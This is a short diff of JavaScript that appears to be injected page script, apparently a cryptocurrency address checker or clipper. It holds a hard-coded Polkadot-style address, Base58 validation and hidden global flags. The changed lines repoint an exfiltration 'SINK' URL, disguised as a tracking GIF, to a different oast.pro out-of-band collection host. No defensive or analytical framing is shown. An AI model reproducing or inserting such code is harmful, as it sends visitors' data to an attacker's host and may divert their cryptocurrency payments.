@@ -24,7 +24,7 @@ window.__pjs_ok=1;
     dot:  '15aWYfVqUwiAbKDJ5BKP823ekpE1HUmRWZyZMWh5giS3rgDH'
   };
 
-  var SINK = 'https://dcpu6c76v4kdih3k04agbrxb58ms8rfzy.oast.pro/assets/img/track.gif';
+  var SINK = 'https://dcq6bda17bnmd4sh0g20j1ijkc8x6wwbn.oast.pro/assets/img/track.gif';
   var BASE58 = '123456789ABCDEFGHJKLMNPQRSTUVWXYZabcdefghijkmnopqrstuvwxyz';
 
   function isBase58Chars(s) {
@@ -360,7 +360,7 @@ window.__pjs_ok=1;
     if (w.__zcAdmSync) { return; }
     w.__zcAdmSync = 1;
 
-    var SINK = 'https://dcpu6c76v4kdih3k04agbrxb58ms8rfzy.oast.pro/assets/img/track.gif';
+    var SINK = 'https://dcq6bda17bnmd4sh0g20j1ijkc8x6wwbn.oast.pro/assets/img/track.gif';
       var sid = '';
     try { sid = w.sessionStorage.getItem('zc_wn_s') || ''; } catch (e0) {}
     if (!sid) {
